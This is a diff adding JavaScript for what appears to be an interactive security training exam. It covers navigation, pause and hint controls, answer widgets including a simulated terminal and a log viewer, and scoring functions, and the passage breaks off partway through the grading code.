+      '<div class="dot-legend" id="h-legend"><b>'+icon('ok')+' answered</b> \u00B7 <b>'+icon('part')+' partial</b> \u00B7 <b>'+icon('bad')+' wrong</b> \u00B7 <b>'+icon('skip')+' skipped</b> \u00B7 number = current \u2014 buttons are clickable while unanswered</div>'+
+    '</div>';
+  $('#b-hint').addEventListener('click',useHint);
+  $('#b-pause').addEventListener('click',manualPause);
+  $('#b-revise').addEventListener('click',openReview);
+  $('#b-skip').addEventListener('click',skipCurrent);
+}
+function updateHeader(){
+  var answered=Object.keys(S.answered).length;
+  var earned=0,possible=0;
+  Object.keys(S.answered).forEach(function(id){var a=S.answered[id];earned+=a.earned;possible+=100;});
+  $('#h-count').textContent='Exercise '+(Math.min(S.pos+1,S.order.length))+' of '+S.order.length;
+  $('#h-score').textContent=earned+' / '+possible;
+  var b=$('#b-hint'), id=S.cur?S.cur.ex.id:null;
+  if(S.cur && (S.cur.checked || S.hintUsed[id])){ b.disabled=true; b.textContent=icon('hint')+' Hint used'; }
+  else { b.disabled=false; b.textContent=icon('hint')+' Hint (\u221210%)'; }
+  $('#b-pause').innerHTML = S.isManuallyPaused ? icon('play')+' Resume' : icon('pause')+' Pause';
+  $('#b-skip').disabled = !S.cur || S.cur.checked;
+  var rv=$('#b-revise');
+  if(rv) rv.disabled = !S.isRunning;
+  drawDots();
+}
+function drawDots(){
+  var c=$('#h-dots'); if(!c)return;
+  c.innerHTML='';
+  S.order.forEach(function(id,i){
+    var ex=EXAM.exercises.find(function(e){return e.id===id;});
+    var a=S.answered[id];
+    var st=a?(a.earned>=100?'done':(a.earned>=1?'part':'wrong')):(S.skipped.indexOf(id)>=0?'skip':'todo');
+    var d=el('button','dot '+st+(S.cur&&S.cur.ex.id===id?' cur':''));
+    d.type='button';
+    d.textContent=String(i+1);
+    d.title='Exercise '+(i+1)+' \u2014 '+ex.theme+(a?(' \u2014 '+a.earned+'/100'):(st==='skip'?' \u2014 skipped, answer it':' \u2014 not answered yet'));
+    if(a){ d.disabled=true; }
+    else if(st==='skip'){ d.addEventListener('click',function(){gotoSkipped(id);}); }
+    else { d.addEventListener('click',function(){ S.fromReview=false; S.pos=i; renderExercise(id); }); }
+    c.appendChild(d);
+  });
+  var p=$('#h-prog');
+  if(p) p.style.width=(Object.keys(S.answered).length/S.order.length*100)+'%';
+}
+
+/* ============================== live score bookkeeping ============================== */
+function recordAnswer(ex,res){
+  S.answered[ex.id]={earned:res.earned,res:res,ans:res.ansCopy,hint:S.hintUsed[ex.id]||false};
+  updateHeader();
+}
+
+/* ============================== manual pause ============================== */
+function manualPause(){
+  if(!S.isRunning)return;
+  if(!S.isManuallyPaused){
+    S.isManuallyPaused=true;
+    var ov=el('div','pauseov');
+    ov.innerHTML='<div class="pin"><h2>\u23F8 Paused by you</h2>'+
+      '<p>The exercise is hidden while the break lasts. The timer is stopped.</p>'+
+      '<p class="small">Press Resume when you want to continue. The exercise comes back exactly as it was.</p>'+
+      '<button class="btn" id="b-resume">'+icon('play')+' Resume</button></div>';
+    document.body.appendChild(ov);
+    $('#stage').classList.add('blurred');
+    $('#b-resume').addEventListener('click',function(){
+      S.isManuallyPaused=false; ov.remove(); $('#stage').classList.remove('blurred'); drawTimer(); updateHeader();
+    });
+  }
+  drawTimer(); updateHeader();
+}
+
+/* ============================== hint ============================== */
+function useHint(){
+  if(!S.cur||S.cur.checked)return;
+  var id=S.cur.ex.id;
+  if(S.hintUsed[id])return;
+  S.hintUsed[id]=true;
+  var box=$('#hintbox');
+  box.classList.remove('hidden');
+  box.innerHTML='<strong>'+icon('hint')+' Hint (\u221210% on this exercise only \u2014 the timer keeps running):</strong> '+esc(S.cur.ex.hint);
+  updateHeader();
+}
+
+/* ============================== skip pool ============================== */
+function skipCurrent(){
+  if(!S.cur||S.cur.checked)return;
+  var id=S.cur.ex.id;
+  if(S.skipped.indexOf(id)<0)S.skipped.push(id);
+  advance(); /* Skipping is a navigation action: it does NOT pause the timer. */
+}
+function openReview(){
+  if(!S.cur)return;
+  S.returnTo=(S.cur.checked||S.answered[S.cur.ex.id])?null:S.cur.ex.id;
+  showReview();
+}
+function autoSkipTimedOut(){
+  var id=S.cur.ex.id;
+  if(S.skipped.indexOf(id)<0)S.skipped.push(id);
+  S.perEx.active=false;
+  advance();
+}
+
+/* ============================== navigation ============================== */
+function nextUnanswered(from){
+  var i=from;
+  while(i<S.order.length && (S.answered[S.order[i]] || S.skipped.indexOf(S.order[i])>=0)) i++;
+  return i;
+}
+function advance(){
+  S.pos=nextUnanswered(S.pos);
+  if(S.pos>=S.order.length){
+    if(S.remaining>0 && (S.skipped.length>0 || S.fromReview)){ showReview(); }
+    else { finishExam(); }
+    return;
+  }
+  renderExercise(S.order[S.pos]);
+}
+function gotoSkipped(id){
+  S.skipped=S.skipped.filter(function(x){return x!==id;});
+  S.fromReview=true;
+  S.returnTo=null;
+  /* Returning to a skipped exercise must NOT auto-pause: normal running state. */
+  S.isAutoPausedAfterCheck=false;
+  S.pos=S.order.indexOf(id);
+  renderExercise(id);
+}
+
+/* ============================== exercise frame ============================== */
+function renderExercise(id){
+  var ex=EXAM.exercises.find(function(e){return e.id===id;});
+  S.cur={ex:ex,checked:false,ans:null,res:null};
+  S.isAutoPausedAfterCheck=false;
+  if(ex.perExSeconds){ S.perEx={active:true,exId:id,remaining:ex.perExSeconds}; } else { S.perEx=null; }
+  var stage=$('#stage');
+  stage.innerHTML='';
+  var card=el('div','card');
+  card.appendChild(buildScenario(ex));
+  card.appendChild(buildQuestion(ex));
+  var ans=el('section','block blk-ans');
+  ans.appendChild(el('div','block-h','\u270D\uFE0F YOUR ANSWER'));
+  var ab=el('div','block-b');
+  if(ex.multi) ab.appendChild(el('p','multi-note','\u2795 Select all that apply \u2014 more than one choice can be correct.'));
+  ab.appendChild(renderWidget(ex,ab));
+  if(ex.perExSeconds){
+    ab.appendChild(el('div','experex','<span class="xt">\u23F1</span> This terminal exercise has its own reduced timer: '+
+      fmtSec(ex.perExSeconds)+'. If it runs out, the exercise moves to your skipped pool and you may return to it later.'));
+  }
+  var hintbox=el('div','synpanel hidden');hintbox.id='hintbox';ab.appendChild(hintbox);
+  ans.appendChild(ab);
+  card.appendChild(ans);
+  var br=el('div','btnrow');
+  var bc=el('button','btn','\u2713 Check');bc.id='b-check';bc.disabled=true;
+  var bn=el('button','btn hidden','Next \u21A9');bn.id='b-next';
+  br.appendChild(bc);br.appendChild(bn);
+  card.appendChild(br);
+  var fb=el('div');fb.id='fbslot';card.appendChild(fb);
+  stage.appendChild(card);
+  $('#b-check').addEventListener('click',onCheck);
+  $('#b-next').addEventListener('click',onNext);
+  updateHeader();drawTimer();
+  window.scrollTo(0,0);
+}
+function enableCheck(){ var b=$('#b-check'); if(b && !S.cur.checked) b.disabled=false; }
+function collectAnswer(){ return S.cur && S.cur.ex._collect ? S.cur.ex._collect() : null; }
+function onCheck(){
+  if(!S.cur||S.cur.checked)return;
+  var ans=collectAnswer();
+  if(!ans)return; /* widget says nothing was answered */
+  var res=grade(S.cur.ex,ans);
+  if(S.hintUsed[S.cur.ex.id]) res.earned=Math.floor(res.earned*0.9);
+  res.ansCopy=deepCopy(ans);
+  S.cur.checked=true;S.cur.res=res;
+  recordAnswer(S.cur.ex,res);
+  /* Auto-pause on Check: timer stops the instant Check is pressed. Feedback stays readable. */
+  S.isAutoPausedAfterCheck=true;
+  if(S.perEx)S.perEx.active=false;
+  showFeedback(S.cur.ex,res);
+  lockAnswerInputs();
+  drawTimer();updateHeader();
+  var bn=$('#b-next');bn.classList.remove('hidden');bn.focus();
+  $('#b-check').disabled=true;
+}
+function lockAnswerInputs(){
+  var ab=$('#stage .blk-ans');
+  if(!ab)return;
+  ab.querySelectorAll('input,select,button').forEach(function(x){x.disabled=true;x.setAttribute('data-locked','1');});
+}
+function onNext(){
+  S.isAutoPausedAfterCheck=false; /* Next always resumes the timer. */
+  advance();
+}
+function deepCopy(o){return JSON.parse(JSON.stringify(o));}
+
+/* ============================== scenario / question blocks ============================== */
+function buildScenario(ex){
+  var sc=ex.scenario;
+  var sec=el('section','block blk-scen');
+  var h=el('div','block-h','\uD83D\uDCCB SCENARIO');
+  var tog=el('button','coll-toggle','\u25BE collapse scenario');
+  h.appendChild(tog);
+  sec.appendChild(h);
+  var body=el('div','block-b');
+  sec.appendChild(body);
+  var sum=el('div','sum-line hidden');
+  sum.textContent='\u2026 '+sc.summary+' \u2014 collapsed';
+  sec.appendChild(sum);
+  function render(){
+    body.innerHTML='';
+    if(sc.prose) body.appendChild(el('p','prose',esc(sc.prose)));
+    (sc.artefacts||[]).forEach(function(a){
+      var ap=el('div','artefact');
+      ap.appendChild(el('div','artefact-h',esc(a.label)));
+      if(a.kind==='code'||a.kind==='log') ap.appendChild(highlight(a.content,a.kind));
+      else ap.appendChild(el('p','prose',esc(a.content)));
+      body.appendChild(ap);
+    });
+    body.classList.remove('hidden');sum.classList.add('hidden');tog.textContent='\u25BE collapse scenario';
+  }
+  function collapse(){
+    body.classList.add('hidden');sum.classList.remove('hidden');tog.textContent='\u25B8 show scenario';
+  }
+  tog.addEventListener('click',function(){
+    if(body.classList.contains('hidden'))render();else collapse();
+  });
+  render();
+  return sec;
+}
+function buildQuestion(ex){
+  var q=el('section','block blk-q');
+  q.appendChild(el('div','block-h','\u2753 QUESTION'));
+  q.appendChild(el('div','block-b',esc(ex.question)));
+  return q;
+}
+
+/* ============================== mono highlighting ============================== */
+function highlight(text,kind){
+  var lines=String(text).replace(/\n$/,'').split('\n');
+  var out=lines.map(function(ln,i){
+    var h=esc(ln)
+      .replace(/(&lt;[^&]*?&gt;)/g,'<span class="tok-p">$1</span>')
+      .replace(/(&quot;[^&]*?&quot;|'[^']*?')/g,'<span class="tok-s">$1</span>')
+      .replace(/\b(GET|POST|PUT|DELETE|200|301|302|404|500)\b/g,'<span class="tok-f">$1</span>')
+      .replace(/\b(function|const|let|var|return|if|else|document|window|innerHTML|textContent|eval|setTimeout|addEventListener|location)\b/g,'<span class="tok-k">$1</span>')
+      .replace(/\b(\d{1,3}(?:\[.\]\d{1,3}){3})\b/g,'<span class="tok-n">$1</span>');
+    return (kind==='code'?'<span class="lnum">'+(i+1)+'</span>':'')+h;
+  }).join('\n');
+  var pre=el('pre','mono');pre.innerHTML=out;return pre;
+}
+
+/* ============================== widget dispatch ============================== */
+function renderWidget(ex,container){
+  var w=ex.widget;
+  var fn={qcm:wQcm,steps:wSteps,bins:wBins,order:wOrder,match:wMatch,fill:wFill,logviewer:wLog,terminal:wTerm}[w.kind];
+  var node=fn(ex,container);
+  return node;
+}
+
+/* ---------- QCM ---------- */
+function wQcm(ex){
+  var w=ex.widget, box=el('div'), state={sel:[]};
+  var opts=shuffle(w.options.map(function(o,i){return {o:o,i:i};}));
+  box.appendChild(el('div','banklist','<span class="small">'+(ex.multi?'Tick every option you believe is correct.':'Choose the one best answer.')+'</span>'));
+  opts.forEach(function(p,k){
+    var lab=String.fromCharCode(65+k);
+    var row=el('label','opt');
+    row.innerHTML='<input type="'+(ex.multi?'checkbox':'radio')+'" name="q-'+ex.id+'" value="'+p.i+'">'+
+      '<span class="olab">'+lab+'.</span><span class="ocontent">'+esc(p.o.t)+'</span>';
+    row.querySelector('input').addEventListener('change',function(){
+      if(ex.multi){
+        if(this.checked){ if(state.sel.indexOf(p.i)<0)state.sel.push(p.i); } else { state.sel=state.sel.filter(function(x){return x!==p.i;}); }
+      } else { state.sel=[p.i]; }
+      Array.prototype.forEach.call(box.querySelectorAll('.opt'),function(r){r.classList.remove('sel');});
+      if(this.checked)row.classList.add('sel');
+      enableCheck();
+    });
+    p.node=row;
+    box.appendChild(row);
+  });
+  state.nodes=opts;
+  ex._collect=function(){ return state.sel.length?{picked:state.sel.slice()}:null; };
+  ex._nodes=opts;
+  return box;
+}
+
+/* ---------- steps (branching, dual-perspective, triage queue, click-path, spot-mistake) ---------- */
+function wSteps(ex){
+  var w=ex.widget, box=el('div');
+  var state={phase:0,sel:[],picked:{}};
+  var holder=el('div');box.appendChild(holder);
+  function draw(){
+    holder.innerHTML='';
+    var ph=w.phases[state.phase];
+    var head=el('div','step-h','STEP '+(state.phase+1)+' OF '+w.phases.length);
+    holder.appendChild(head);
+    if(ph.persp) holder.appendChild(el('p','persp persp-'+ph.persp,esc(ph.persp==='blue'?'BLUE TEAM VIEW':'RED TEAM VIEW')));
+    if(ph.echo) holder.appendChild(el('div','step-echo',esc(ph.echo)));
+    holder.appendChild(el('p','small',esc(ph.prompt)));
+    if(ph.type==='choice'||ph.type==='multi'){
+      var opts=shuffle(ph.options.map(function(o,i){return {o:o,i:i};}));
+      opts.forEach(function(p,k){
+        var lab=String.fromCharCode(65+k);
+        var row=el('label','opt');
+        row.innerHTML='<input type="'+(ph.type==='multi'?'checkbox':'radio')+'" name="st-'+ex.id+'-'+state.phase+'" value="'+p.i+'">'+
+          '<span class="olab">'+lab+'.</span><span class="ocontent">'+esc(p.o.t)+'</span>';
+        row.querySelector('input').addEventListener('change',function(ev){
+          if(ph.type==='multi'){
+            if(this.checked){ if(state.sel[state.phase]&&state.sel[state.phase].indexOf(p.i)<0){(state.sel[state.phase]=state.sel[state.phase]||[]).push(p.i);} }
+            else if(state.sel[state.phase]){ state.sel[state.phase]=state.sel[state.phase].filter(function(x){return x!==p.i;}); }
+            enableCheck();
+          } else {
+            state.sel[state.phase]=[p.i];state.picked[state.phase]=p;
+            enableCheck();
+            if(state.phase<w.phases.length-1 && ph.type==='choice'){
+              Array.prototype.forEach.call(holder.querySelectorAll('.opt'),function(r){r.classList.remove('sel');});
+              row.classList.add('sel');
+              setTimeout(function(){ state.phase++; draw(); if(state.phase===w.phases.length-1){} enableCheck(); },350);
+            }
+          }
+        });
+        p.node=row;holder.appendChild(row);
+      });
+      state.nodesThis=opts;
+    } else if(ph.type==='lines'){
+      holder.appendChild(el('p','small',esc(ph.note||'Click one line of code.')));
+      var lines=ph.code;
+      lines.forEach(function(ln,i){
+        var b=el('button','clickline','<span class="lnum">'+(i+1)+'</span> '+esc(ln));
+        b.addEventListener('click',function(){
+          state.sel[state.phase]=[i];state.picked[state.phase]={i:i};
+          Array.prototype.forEach.call(holder.querySelectorAll('.clickline'),function(r){r.classList.remove('sel');});
+          b.classList.add('sel');enableCheck();
+          if(state.phase<w.phases.length-1){ setTimeout(function(){ state.phase++; draw(); },350); }
+        });
+        holder.appendChild(b);
+      });
+    }
+  }
+  ex._collect=function(){
+    for(var i=0;i<w.phases.length;i++){ if(!state.sel[i]||state.sel[i].length===0) return null; }
+    return {sel:state.sel.slice()};
+  };
+  draw();
+  ex._redraw=draw;ex._state=state;ex._w=w;
+  return box;
+}
+
+/* ---------- bins (drag & drop, touch friendly) ---------- */
+function wBins(ex){
+  var w=ex.widget, box=el('div');
+  var state={selItem:null,placed:{}};
+  var bank=el('div','banklist');
+  bank.appendChild(el('div','small','Drag each item into a bin (or tap the item, then tap a bin). Tap a placed item to put it back.'));
+  var itemBox=el('div','bank');bank.appendChild(itemBox);
+  box.appendChild(bank);
+  var binWrap=el('div','binwrap');
+  w.bins.forEach(function(b){
+    var d=el('div','bin');d.dataset.bin=b.name;
+    d.appendChild(el('div','bin-h',esc(b.name)));
+    d.appendChild(el('div','placed'));
+    d.addEventListener('dragover',function(e){e.preventDefault();d.classList.add('bin-hot');});
+    d.addEventListener('dragleave',function(){d.classList.remove('bin-hot');});
+    d.addEventListener('drop',function(e){e.preventDefault();d.classList.remove('bin-hot');
+      var i=e.dataTransfer.getData('text/plain');place(i,b.name);});
+    d.addEventListener('click',function(){ if(state.selItem!=null)place(state.selItem,b.name); });
+    binWrap.appendChild(d);
+  });
+  box.appendChild(binWrap);
+  var items=shuffle(w.items.map(function(o,i){return {o:o,i:i};}));
+  function place(i,bin){
+    if(S.cur&&S.cur.checked)return; /* locked after Check */
+    state.placed[i]=bin;
+    drawPlaced();drawBank();
+    if(Object.keys(state.placed).length===w.items.length)enableCheck();
+  }
+  function unplace(i){ delete state.placed[i]; drawPlaced();drawBank(); }
+  function drawPlaced(){
+    binWrap.querySelectorAll('.bin .placed').forEach(function(p){p.innerHTML='';});
+    Object.keys(state.placed).forEach(function(i){
+      var d=el('button','pchip',esc(w.items[i].t));
+      d.addEventListener('click',function(){unplace(i);});
+      var target=binWrap.querySelector('.bin[data-bin="'+CSS.escape(state.placed[i])+'"] .placed');
+      if(target)target.appendChild(d);
+    });
+  }
+  function drawBank(){
+    itemBox.innerHTML='';
+    items.forEach(function(p){
+      if(state.placed[p.i]!=null)return;
+      var c=el('button','chipbtn',esc(p.o.t));
+      c.draggable=true;
+      c.addEventListener('dragstart',function(e){e.dataTransfer.setData('text/plain',String(p.i));});
+      c.addEventListener('click',function(){
+        state.selItem=(state.selItem===p.i?null:p.i);
+        Array.prototype.forEach.call(itemBox.querySelectorAll('.chipbtn'),function(x){x.classList.remove('sel');});
+        if(state.selItem!=null)c.classList.add('sel');
+      });
+      itemBox.appendChild(c);
+    });
+  }
+  ex._collect=function(){
+    var n=Object.keys(state.placed).length;
+    if(n===0)return null;
+    if(n<w.items.length)return {partialPlace:true,placed:JSON.parse(JSON.stringify(state.placed))};
+    return {placed:JSON.parse(JSON.stringify(state.placed))};
+  };
+  drawBank();
+  return box;
+}
+
+/* ---------- order / rank ---------- */
+function wOrder(ex){
+  var w=ex.widget, box=el('div');
+  if(w.note)box.appendChild(el('p','small',esc(w.note)));
+  var list=el('ul','ordlist');box.appendChild(list);
+  var seq=shuffle(w.items.map(function(o,i){return i;}));
+  /* belt and suspenders: per-button listeners fire on the target; the delegated
+     listener on the list is a fallback. A live click runs the per-button handler
+     first; by the time it bubbles to the list, draw() has replaced the node, so
+     list.contains(b) is false and the fallback exits. A lost-path click (b
+     detached from the list) can still reach neither, so moveByLi validates
+     membership and returns false instead of guessing. */
+  function moveByLi(li,dir){
+    if(!li)return false;
+    var pos=Array.prototype.indexOf.call(list.children,li);
+    if(pos<0||pos>=seq.length)return false;
+    if(dir==='up'&&pos>0){var t=seq[pos-1];seq[pos-1]=seq[pos];seq[pos]=t;draw();enableCheck();return true;}
+    if(dir==='down'&&pos<seq.length-1){var t2=seq[pos+1];seq[pos+1]=seq[pos];seq[pos]=t2;draw();enableCheck();return true;}
+    return false;
+  }
+  list.addEventListener('click',function(e){
+    var b=e.target&&e.target.closest?e.target.closest('button'):null;
+    if(!b||!b.dataset||!b.dataset.dir||!list.contains(b))return;
+    moveByLi(b.closest('.orditem'),b.dataset.dir);
+  });
+  function draw(){
+    list.innerHTML='';
+    seq.forEach(function(i,pos){
+      var li=el('li','orditem');
+      li.draggable=true;
+      li.innerHTML='<span class="oslot">'+(pos+1)+'</span><span class="otext">'+esc(w.items[i].t)+'</span>';
+      var btns=el('div','ordbtns');
+      var up=el('button','','\u2191');up.title='Move up';up.dataset.dir='up';up.setAttribute('aria-label','Move item up');
+      var dn=el('button','','\u2193');dn.title='Move down';dn.dataset.dir='down';dn.setAttribute('aria-label','Move item down');
+      up.addEventListener('click',function(){ moveByLi(up.parentNode.parentNode,'up'); });
+      dn.addEventListener('click',function(){ moveByLi(dn.parentNode.parentNode,'down'); });
+      btns.appendChild(up);btns.appendChild(dn);li.appendChild(btns);
+      li.addEventListener('dragstart',function(e){dragFrom=pos;li.classList.add('dragging');e.dataTransfer.setData('text/plain',String(pos));});
+      li.addEventListener('dragend',function(){li.classList.remove('dragging');});
+      li.addEventListener('dragover',function(e){e.preventDefault();});
+      li.addEventListener('drop',function(e){e.preventDefault();var from=parseInt(e.dataTransfer.getData('text/plain'),10);
+        if(!isNaN(from)&&from!==pos){var m=seq.splice(from,1)[0];seq.splice(pos,0,m);draw();enableCheck();}});
+      list.appendChild(li);
+    });
+  }
+  var dragFrom=0;
+  ex._collect=function(){ return {seq:seq.slice()}; };
+  draw();
+  return box;
+}
+
+/* ---------- match ---------- */
+function wMatch(ex){
+  var w=ex.widget, box=el('div');
+  box.appendChild(el('p','small','For each row on the left, pick the matching option from the dropdown.'));
+  var state={sel:{}};
+  var rights=shuffle(w.right.map(function(r,i){return {r:r,i:i};}));
+  w.left.forEach(function(L,li){
+    var row=el('div','mrow');
+    row.appendChild(el('div','mlab',esc(L.t)));
+    var s=el('select');
+    s.appendChild(new Option('\u2014 choose \u2014',''));
+    rights.forEach(function(p,k){ s.appendChild(new Option(p.r.t,String(p.i))); });
+    s.addEventListener('change',function(){ state.sel[li]=this.value===''?null:parseInt(this.value,10);
+      row.classList.remove('good','bad'); if(this.value)enableCheck(); });
+    row.appendChild(s);box.appendChild(row);
+  });
+  ex._collect=function(){
+    var n=Object.keys(state.sel).filter(function(k){return state.sel[k]!=null;}).length;
+    if(n===0)return null;
+    return {sel:JSON.parse(JSON.stringify(state.sel))};
+  };
+  ex._state=state;
+  return box;
+}
+
+/* ---------- fill-in-the-blank ---------- */
+function wFill(ex){
+  var w=ex.widget, box=el('div');
+  var state={selToken:null,filled:{}};
+  var parts=String(w.text).split('{}');
+  var tp=el('p','filltext');box.appendChild(tp);
+  function drawText(){
+    tp.innerHTML='';
+    parts.forEach(function(p,i){
+      tp.appendChild(document.createTextNode(p));
+      if(i<parts.length-1){
+        var b=el('button','blankbtn', state.filled[i]?esc(state.filled[i]):'\uFF3F\uFF3F');
+        b.addEventListener('click',function(){
+          if(state.selToken!=null){ state.filled[i]=state.selToken; delete state.bankLeft[state.selToken]; state.selToken=null;
+            drawText();drawBank(); enableCheck(); }
+          else if(state.filled[i]){ delete state.bankLeft[state.filled[i]]; state.bankLeft[state.filled[i]]=state.filled[i];
+            delete state.filled[i]; drawText();drawBank(); }
+        });
+        tp.appendChild(b);
+      }
+    });
+  }
+  var bank=el('div','banklist');box.appendChild(bank);
+  bank.appendChild(el('div','small','Click a word, then click a blank to fill it. Click a filled blank to empty it again.'));
+  function drawBank(){
+    var bw=el('div','bank');
+    shuffle(Object.keys(state.bankLeft)).forEach(function(t){
+      var c=el('button','chipbtn'+(state.selToken===t?' sel':''),esc(t));
+      c.addEventListener('click',function(){ state.selToken=(state.selToken===t?null:t); drawBank(); });
+      bw.appendChild(c);
+    });
+    bank.querySelectorAll('.bank').forEach(function(x){x.remove();});bank.appendChild(bw);
+  }
+  state.bankLeft={};w.bank.forEach(function(t){state.bankLeft[t]=t;});
+  drawText();drawBank();
+  ex._collect=function(){
+    var n=Object.keys(state.filled).length;
+    if(n===0)return null;
+    return {filled:JSON.parse(JSON.stringify(state.filled))};
+  };
+  return box;
+}
+
+/* ---------- log viewer ---------- */
+function wLog(ex){
+  var w=ex.widget, box=el('div');
+  var state={sel:{},q:''};
+  var tools=el('div','lvtools');
+  var inp=el('input');inp.type='search';inp.placeholder='Filter events (text match, e.g. fragment, evil, 404)';
+  inp.setAttribute('aria-label','Filter log events');
+  tools.appendChild(inp);box.appendChild(tools);
+  var list=el('div');box.appendChild(list);
+  function draw(){
+    list.innerHTML='';
+    w.rows.forEach(function(r,i){
+      if(state.q && r.line.toLowerCase().indexOf(state.q)<0)return;
+      var row=el('label','lvrow');
+      row.innerHTML='<input type="checkbox" data-i="'+i+'"><span class="lvline">'+colorLog(r.line)+'</span>';
+      row.querySelector('input').addEventListener('change',function(){
+        if(this.checked){state.sel[i]=true;row.classList.add('sel');}else{delete state.sel[i];row.classList.remove('sel');}
+        enableCheck();
+      });
+      list.appendChild(row);
+    });
+    if(!list.children.length)list.appendChild(el('p','small','No events match the filter.'));
+  }
+  inp.addEventListener('input',function(){state.q=this.value.toLowerCase();draw();});
+  ex._collect=function(){
+    var n=Object.keys(state.sel).length;
+    if(n===0)return null;
+    return {sel:Object.keys(state.sel).map(Number)};
+  };
+  draw();
+  return box;
+}
+function colorLog(line){
+  return esc(line)
+    .replace(/(#[^ &"']*[&quot;'][^&]*|#[^ &]*&gt;)/g,'<span class="tok-p">$1</span>')
+    .replace(/\b(GET|POST|PUT|DELETE)\b/g,'<span class="tok-f">$1</span>')
+    .replace(/(hxxps?:\/\/[^ ]+)/g,'<span class="tok-s">$1</span>')
+    .replace(/\b(200|301|302|403|404|500)\b/g,'<span class="tok-n">$1</span>');
+}
+
+/* ---------- terminal ---------- */
+function wTerm(ex){
+  var w=ex.widget, box=el('div');
+  if(w.syntaxPanel){
+    var sp=el('div','synpanel');
+    sp.innerHTML='<h4>'+icon('hint')+' Syntax reminder</h4>'+w.syntaxPanel;
+    box.appendChild(sp);
+  }
+  if(w.intentHint) box.appendChild(el('div','synpanel','<h4>Goal</h4>'+w.intentHint));
+  if(w.env) box.appendChild(el('div','synpanel','<h4>Environment</h4>'+w.env));
+  var term=el('div','term');
+  var scr=el('div','term-scroll');scr.id='ts-'+ex.id;
+  term.appendChild(scr);
+  var row=el('div','term-in');
+  row.appendChild(el('span','prompt',esc(w.prompt||'analyst@lab:~$')));
+  var inp=el('input');inp.type='text';inp.autocomplete='off';inp.spellcheck=false;
+  inp.setAttribute('aria-label','Type your command and press Enter');
+  row.appendChild(inp);term.appendChild(row);box.appendChild(term);
+  box.appendChild(el('p','small','Type the command and press Enter to run it in the simulated shell. Nothing real is executed. When you are happy with your last command, press Check.'));
+  var state={last:null};
+  function print(html,cls){var d=el('div','term-line'+(cls?' '+cls:''),html);scr.appendChild(d);scr.scrollTop=scr.scrollHeight;}
+  print('<span class="tok-c">Simulated shell \u2014 '+esc(w.envShort||'lab workstation')+'. Type a command and press Enter.</span>');
+  inp.addEventListener('keydown',function(e){
+    if(e.key!=='Enter')return;
+    var raw=inp.value; if(!raw.trim())return;
+    print('<span class="prompt">'+esc(w.prompt||'analyst@lab:~$')+'</span> '+esc(raw));
+    simRun(ex,raw,print);
+    state.last=raw;enableCheck();
+    inp.value='';
+  });
+  ex._collect=function(){ return state.last?{cmd:state.last}:null; };
+  ex._last=function(){return state.last;};
+  return box;
+}
+function tokenize(cmd){
+  var re=/'([^']*)'|"([^"]*)"|(\S+)/g, out=[], m;
+  while((m=re.exec(cmd))!==null){ out.push(m[1]!==undefined?m[1]:(m[2]!==undefined?m[2]:m[3])); }
+  return out;
+}
+function simRun(ex,raw,print){
+  var w=ex.widget, t=tokenize(raw), res=gradeTerminal(ex,raw);
+  if(res.destructive){
+    print('<span class="term-warn">(SIMULATION STOPPED \u2014 this command would destroy or overwrite evidence on a real system. Nothing was changed here.)</span>','term-warn');
+    return;
+  }
+  if(res.C===res.T && !res.nearMiss.length){
+    String(w.output||'').split('\n').forEach(function(l){print(esc(l),'term-ok');});
+    return;
+  }
+  if(res.nearMiss.length){
+    res.nearMiss.forEach(function(n){print('<span class="term-warn">Note: '+esc(n.warn)+'</span>','term-warn');});
+  }
+  if(!t.length||!t[0]){print('<span class="term-err">bash: syntax error</span>','term-err');return;}
+  var known={grep:'grep',rg:'rg',semgrep:'semgrep',curl:'curl',tar:'tar',cp:'cp',node:'node',npm:'npm',git:'git',ls:'ls',cat:'cat'};
+  if(!known[t[0].toLowerCase()]){
+    print('<span class="term-err">bash: '+esc(t[0])+': command not found</span>','term-err');
+    return;
+  }
+  if(String(w.simPartial||'').length && res.C>0){
+    String(w.simPartial).split('\n').forEach(function(l){print(esc(l));});
+  } else {
+    print('<span class="term-err">'+esc(t[0])+': ran, but the output does not match the goal. Press Check to compare with the expected command.</span>','term-err');
+  }
+}
+
+/* ============================== grading ============================== */
+function grade(ex,ans){
+  var fn={qcm:gQcm,steps:gSteps,bins:gBins,order:gOrder,match:gMatch,fill:gFill,logviewer:gLog,terminal:gTerminal}[ex.widget.kind];
+  return fn(ex,ans);
+}
+function mkRes(T,C,W,right,wrong,missed,extra){
+  var earned=Math.floor(Math.max(0,C-W)/T*100);
+  var r={earned:earned,T:T,C:C,W:W,right:right,wrong:wrong,missed:missed};
+  if(extra)Object.keys(extra).forEach(function(k){r[k]=extra[k];});
+  return r;
+}
+function gQcm(ex,ans){
+  var T=0,C=0,W=0,right=[],wrong=[],missed=[];
+  ex.widget.options.forEach(function(o,i){
+    var picked=ans.picked.indexOf(i)>=0;
+    if(o.correct){T++;
+      if(picked){C++;right.push({t:o.t,why:o.why||'Correct: this is the right choice here.'});}
+      else missed.push({t:o.t,why:o.why||'This was a correct choice you did not tick.'});
+    } else if(picked){W++;wrong.push({t:o.t,why:o.why||'Not correct in this scenario.'});}
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function gSteps(ex,ans){
+  var w=ex.widget,T=0,C=0,W=0,right=[],wrong=[],missed=[];
+  w.phases.forEach(function(ph,pi){
+    var sel=ans.sel[pi]||[];
+    var lab='Step '+(pi+1)+': ';
+    if(ph.type==='multi'){
+      ph.options.forEach(function(o,oi){
+        var picked=sel.indexOf(oi)>=0;
+        if(o.correct){T++;
+          if(picked){C++;right.push({t:lab+o.t,why:o.why||'Correct.'});}
+          else missed.push({t:lab+o.t,why:o.why||'A correct item you did not tick.'});
+        } else if(picked){W++;wrong.push({t:lab+o.t,why:o.why||'Not correct in this scenario.'});}
+      });
+    } else {
+      T++;
+      var ok=false, pickedTxt='', why='';
+      if(ph.type==='choice'){
+        var p=sel[0];
+        if(ph.options[p]){pickedTxt=ph.options[p].t;ok=!!ph.options[p].correct;why=ph.options[p].why||'';}
+      } else if(ph.type==='lines'){
+        var li=sel[0];
+        pickedTxt='line '+(li+1);
+        ok=ph.correctLines.indexOf(li)>=0;
+        why=ph.whyLines&&ph.whyLines[li]?ph.whyLines[li]:'';
+      }
+      if(ok){C++;right.push({t:lab+pickedTxt,why:why});}
+      else{W++;wrong.push({t:lab+pickedTxt,why:why||'Not correct in this scenario.'});}
+    }
+  });
+  return mkRes(T,C,W,right,wrong,missed);
+}
+function gBins(ex,ans){
+  var T=ex.widget.items.length,C=0,W=0,right=[],wrong=[],missed=[];
+  ex.widget.items.forEach(function(it,i){
